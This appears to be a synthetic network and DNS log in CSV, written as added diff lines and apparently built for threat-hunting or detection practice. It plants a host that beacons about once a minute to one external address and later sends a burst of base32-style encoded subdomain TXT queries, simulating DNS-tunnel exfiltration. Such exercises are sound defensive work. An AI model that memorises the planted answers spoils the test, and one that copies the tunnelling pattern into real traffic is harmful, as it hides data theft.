+2026-10-20T18:12:15Z,dns,,,,10.20.9.9,,,,,,,,,,,,d7x.cdn.example.net,A,NOERROR
+2026-10-20T18:12:38Z,dns,,,,10.20.0.10,,,,,,,,,,,,d36x.cdn.example.net,A,NOERROR
+2026-10-20T18:12:44Z,dns,,,,10.20.0.7,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T18:12:46Z,dns,,,,10.20.0.6,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T18:12:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:13:13Z,dns,,,,10.20.0.6,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T18:14:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:15:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:16:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:16:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:17:21Z,dns,,,,10.20.0.10,,,,,,,,,,,,gooogle.example,A,NXDOMAIN
+2026-10-20T18:17:56Z,dns,,,,10.20.0.10,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T18:18:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:18:35Z,dns,,,,10.20.0.5,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T18:18:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:19:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:20:10Z,process,,,user06,,,,,,,4688,WS-06,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:21:00Z,dns,,,,10.20.0.12,,,,,,,,,,,,d36x.cdn.example.net,A,NOERROR
+2026-10-20T18:21:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:21:06Z,process,,,user08,,,,,,,4688,WS-08,C:\Program Files\Microsoft\Teams\ms-teams.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:22:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:22:27Z,process,,,user10,,,,,,,4688,WS-10,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:23:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:23:16Z,dns,,,,10.20.0.2,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T18:23:21Z,dns,,,,10.20.0.11,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T18:24:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:24:29Z,dns,,,,10.20.0.12,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:24:29Z,dns,,,,10.20.0.2,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T18:24:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:25:20Z,dns,,,,10.20.0.9,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T18:26:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:26:17Z,dns,,,,10.20.9.9,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T18:26:30Z,dns,,,,10.20.0.13,,,,,,,,,,,,d38x.cdn.example.net,A,NOERROR
+2026-10-20T18:26:42Z,dns,,,,10.20.0.3,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:26:48Z,dns,,,,10.20.0.6,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T18:27:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:27:06Z,process,,,user12,,,,,,,4688,WS-12,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:27:19Z,dns,,,,10.20.0.3,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T18:27:30Z,dns,,,,10.20.0.6,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:28:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:28:57Z,dns,,,,10.20.0.2,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:29:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:29:53Z,dns,,,,10.20.0.9,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T18:30:02Z,dns,,,,10.20.0.13,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T18:30:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:30:31Z,dns,,,,10.20.0.13,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T18:30:57Z,dns,,,,10.20.0.3,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:31:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:31:06Z,dns,,,,10.20.0.2,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T18:31:10Z,dns,,,,10.20.0.4,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T18:31:22Z,process,,,user01,,,,,,,4688,WS-01,C:\Program Files\Microsoft\Teams\ms-teams.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:31:40Z,process,,,user01,,,,,,,4688,WS-01,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:32:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:33:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:33:45Z,dns,,,,10.20.0.9,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T18:33:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:34:12Z,dns,,,,10.20.0.5,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T18:34:33Z,dns,,,,10.20.0.10,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:35:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:35:18Z,dns,,,,10.20.0.11,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:35:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:36:27Z,dns,,,,10.20.0.9,,,,,,,,,,,,d30x.cdn.example.net,A,NOERROR
+2026-10-20T18:36:34Z,dns,,,,10.20.0.10,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T18:37:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:37:15Z,dns,,,,10.20.0.9,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T18:37:23Z,dns,,,,10.20.0.5,,,,,,,,,,,,d30x.cdn.example.net,A,NOERROR
+2026-10-20T18:37:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:38:11Z,dns,,,,10.20.0.6,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T18:38:28Z,dns,,,,10.20.0.9,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T18:38:35Z,dns,,,,10.20.0.6,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:38:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:39:05Z,dns,,,,10.20.0.7,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T18:39:28Z,process,,,user01,,,,,,,4688,WS-01,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:39:46Z,process,,,user04,,,,,,,4688,WS-04,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:39:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:40:09Z,dns,,,,10.20.0.10,,,,,,,,,,,,d11x.cdn.example.net,A,NOERROR
+2026-10-20T18:41:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:41:07Z,process,,,user04,,,,,,,4688,WS-04,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:41:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:42:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:44:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:44:14Z,process,,,user02,,,,,,,4688,WS-02,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:44:51Z,dns,,,,10.20.9.9,,,,,,,,,,,,d17x.cdn.example.net,A,NOERROR
+2026-10-20T18:44:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:46:02Z,dns,,,,10.20.0.7,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:46:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:46:06Z,dns,,,,10.20.0.4,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T18:46:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:47:28Z,dns,,,,10.20.0.5,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T18:48:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:48:11Z,dns,,,,10.20.0.11,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T18:48:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:49:10Z,dns,,,,10.20.0.11,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:49:21Z,dns,,,,10.20.9.9,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T18:50:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:50:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:51:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:52:54Z,dns,,,,10.20.0.13,,,,,,,,,,,,d2x.cdn.example.net,A,NOERROR
+2026-10-20T18:53:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:53:15Z,process,,,user05,,,,,,,4688,WS-05,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:53:40Z,dns,,,,10.20.0.7,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T18:54:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:55:00Z,dns,,,,10.20.0.2,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T18:55:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:55:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:56:30Z,process,,,user09,,,,,,,4688,WS-09,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T18:57:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:57:17Z,dns,,,,10.20.0.9,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T18:57:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:59:00Z,dns,,,,10.20.9.9,,,,,,,,,,,,ojxxombqgawgcy3doqwtinbzga3cyujtfvygc6lsn5wgyo3s.cdn-sync.example,TXT,NOERROR
+2026-10-20T18:59:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T18:59:08Z,dns,,,,10.20.9.9,,,,,,,,,,,,n53tambrfrqwgy3ufuzdanzvgmwfcmznobqxs4tpnrwdw4tp.cdn-sync.example,TXT,NOERROR
+2026-10-20T18:59:16Z,dns,,,,10.20.9.9,,,,,,,,,,,,o4ydamrmmfrwg5bnge2tcmjwfritgllqmf4xe33mnq5xe33x.cdn-sync.example,TXT,NOERROR
+2026-10-20T18:59:24Z,dns,,,,10.20.9.9,,,,,,,,,,,,gaydgldbmnrxiljyha4dsojmkezs24dbpfzg63dmhnzg65zq.cdn-sync.example,TXT,NOERROR
+2026-10-20T18:59:32Z,dns,,,,10.20.9.9,,,,,,,,,,,,ga2cyyldmn2c2mzygezdilcrgmwxaylzojxwy3b3ojxxombq.cdn-sync.example,TXT,NOERROR
+2026-10-20T18:59:40Z,dns,,,,10.20.9.9,,,,,,,,,,,,guwgcy3doqwtmmzzgm4syujtfvygc6lsn5wgyo3sn53tambw.cdn-sync.example,TXT,NOERROR
+2026-10-20T18:59:48Z,dns,,,,10.20.9.9,,,,,,,,,,,,frqwgy3ufuytemrqg4wfcmznobqxs4tpnrwdw4tpo4ydanzm.cdn-sync.example,TXT,NOERROR
+2026-10-20T18:59:56Z,dns,,,,10.20.9.9,,,,,,,,,,,,mfrwg5bngy2tmmbzfritgllqmf4xe33mnq5xe33xgaydqldb.cdn-sync.example,TXT,NOERROR
+2026-10-20T18:59:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:00:04Z,dns,,,,10.20.9.9,,,,,,,,,,,,mnrxiljvhe3tgmzmkezs24dbpfzg63dmhnzg65zqga4syyld.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:00:12Z,dns,,,,10.20.9.9,,,,,,,,,,,,mn2c2mjxgi3dalcrgmwxaylzojxwy3b3ojxxombrgawgcy3d.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:00:20Z,dns,,,,10.20.9.9,,,,,,,,,,,,oqwtsnbrgm4cyujtfvygc6lsn5wgyo3sn53tamjrfrqwgy3u.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:00:28Z,dns,,,,10.20.9.9,,,,,,,,,,,,fuytknjzgawfcmznobqxs4tpnrwdw4tpo4ydcmrmmfrwg5bn.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:00:36Z,dns,,,,10.20.9.9,,,,,,,,,,,,gy4tgmbwfritgllqmf4xe33mnq5xe33xgaytgldbmnrxiljs.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:00:44Z,dns,,,,10.20.9.9,,,,,,,,,,,,gi2dkmbmkezs24dbpfzg63dmhnzg65zqge2cyyldmn2c2mjx.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:00:52Z,dns,,,,10.20.9.9,,,,,,,,,,,,guztalcrgmwxaylzojxwy3b3ojxxombrguwgcy3doqwtknrz.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:00:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:01:00Z,dns,,,,10.20.9.9,,,,,,,,,,,,gqysyujtfvygc6lsn5wgyo3sn53tamjwfrqwgy3ufu2timzr.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:01:08Z,dns,,,,10.20.9.9,,,,,,,,,,,,guwfcmznobqxs4tpnrwdw4tpo4ydcnzmmfrwg5bngqzdembw.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:01:16Z,dns,,,,10.20.9.9,,,,,,,,,,,,fritgllqmf4xe33mnq5xe33xgaytqldbmnrxiljtgaydknzm.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:01:24Z,dns,,,,10.20.9.9,,,,,,,,,,,,kezs24dbpfzg63dmhnzg65zqge4syyldmn2c2ojqgaztklcr.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:01:30Z,dns,,,,10.20.0.12,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T19:01:32Z,dns,,,,10.20.9.9,,,,,,,,,,,,gmwxaylzojxwy3b3ojxxombsgawgcy3doqwtknzyhe3cyujt.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:01:40Z,dns,,,,10.20.9.9,,,,,,,,,,,,fvygc6lsn5wgyo3sn53tamrrfrqwgy3ufu2tmnrugqwfcmzn.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:01:48Z,dns,,,,10.20.9.9,,,,,,,,,,,,obqxs4tpnrwdw4tpo4ydemrmmfrwg5bngezdcmrqfritgllq.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:01:56Z,dns,,,,10.20.9.9,,,,,,,,,,,,mf4xe33mnq5xe33xgazdgldbmnrxiljzha3dambmkezs24db.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:01:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:02:04Z,dns,,,,10.20.9.9,,,,,,,,,,,,pfzg63dmhnzg65zqgi2cyyldmn2c2mrxgeytilcrgmwxaylz.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:02:12Z,dns,,,,10.20.9.9,,,,,,,,,,,,ojxwy3b3ojxxombsguwgcy3doqwtsojqgeysyujtfvygc6ls.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:02:20Z,dns,,,,10.20.9.9,,,,,,,,,,,,n5wgyo3sn53tamrwfrqwgy3ufu3tmobsgywfcmznobqxs4tp.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:02:27Z,dns,,,,10.20.0.12,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T19:02:28Z,dns,,,,10.20.9.9,,,,,,,,,,,,nrwdw4tpo4ydenzmmfrwg5bnhe4dcmbsfritgllqmf4xe33m.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:02:36Z,dns,,,,10.20.9.9,,,,,,,,,,,,nq5xe33xgazdqldbmnrxiljsgmytombmkezs24dbpfzg63dm.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:02:44Z,dns,,,,10.20.9.9,,,,,,,,,,,,hnzg65zqgi4syyldmn2c2nbtge3dqlcrgmwxaylzojxwy3b3.cdn-sync.example,TXT,NOERROR
+2026-10-20T19:03:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:04:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:05:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:05:47Z,dns,,,,10.20.0.9,,,,,,,,,,,,d40x.cdn.example.net,A,NOERROR
+2026-10-20T19:05:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:06:20Z,process,,,user09,,,,,,,4688,WS-09,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T19:06:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:07:17Z,dns,,,,10.20.0.5,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T19:07:23Z,dns,,,,10.20.0.2,,,,,,,,,,,,gooogle.example,A,NXDOMAIN
+2026-10-20T19:07:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:09:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:09:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:10:27Z,dns,,,,10.20.0.11,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T19:10:47Z,process,,,jdoe,,,,,,,4688,WS-07,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T19:10:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:11:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:12:50Z,dns,,,,10.20.0.6,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T19:13:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:14:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:14:14Z,process,,,user02,,,,,,,4688,WS-02,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T19:15:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:15:05Z,process,,,user04,,,,,,,4688,WS-04,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T19:15:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:16:01Z,dns,,,,10.20.0.7,,,,,,,,,,,,d36x.cdn.example.net,A,NOERROR
+2026-10-20T19:16:09Z,dns,,,,10.20.0.4,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T19:16:30Z,dns,,,,10.20.0.2,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T19:16:44Z,dns,,,,10.20.9.9,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T19:16:58Z,dns,,,,10.20.0.10,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T19:17:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:17:53Z,process,,,user09,,,,,,,4688,WS-09,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T19:18:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:19:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:19:25Z,dns,,,,10.20.9.9,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T19:19:53Z,dns,,,,10.20.0.9,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T19:20:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:20:56Z,dns,,,,10.20.0.13,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T19:20:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:21:36Z,dns,,,,10.20.0.13,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T19:21:42Z,dns,,,,10.20.0.3,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T19:22:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:22:14Z,dns,,,,10.20.0.12,,,,,,,,,,,,d5x.cdn.example.net,A,NOERROR
+2026-10-20T19:23:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:23:19Z,dns,,,,10.20.0.7,,,,,,,,,,,,d19x.cdn.example.net,A,NOERROR
+2026-10-20T19:23:26Z,dns,,,,10.20.0.10,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T19:24:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:24:09Z,process,,,user04,,,,,,,4688,WS-04,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T19:24:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:25:13Z,process,,,jdoe,,,,,,,4688,WS-07,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T19:26:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:26:26Z,dns,,,,10.20.0.4,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T19:26:29Z,dns,,,,10.20.0.6,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T19:27:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:27:12Z,dns,,,,10.20.0.10,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T19:27:24Z,dns,,,,10.20.0.11,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T19:27:47Z,dns,,,,10.20.0.4,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T19:27:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:29:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:30:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:30:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:31:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:32:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:34:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:34:29Z,dns,,,,10.20.0.11,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T19:34:31Z,dns,,,,10.20.0.2,,,,,,,,,,,,d2x.cdn.example.net,A,NOERROR
+2026-10-20T19:34:47Z,dns,,,,10.20.0.2,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T19:35:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:35:18Z,dns,,,,10.20.0.12,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T19:36:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:37:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:37:51Z,dns,,,,10.20.0.11,,,,,,,,,,,,d35x.cdn.example.net,A,NOERROR
+2026-10-20T19:37:58Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:38:12Z,dns,,,,10.20.0.12,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T19:38:52Z,dns,,,,10.20.0.4,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T19:39:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:39:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:40:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:42:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:42:43Z,dns,,,,10.20.9.9,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T19:42:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:43:24Z,dns,,,,10.20.0.9,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T19:44:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:45:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
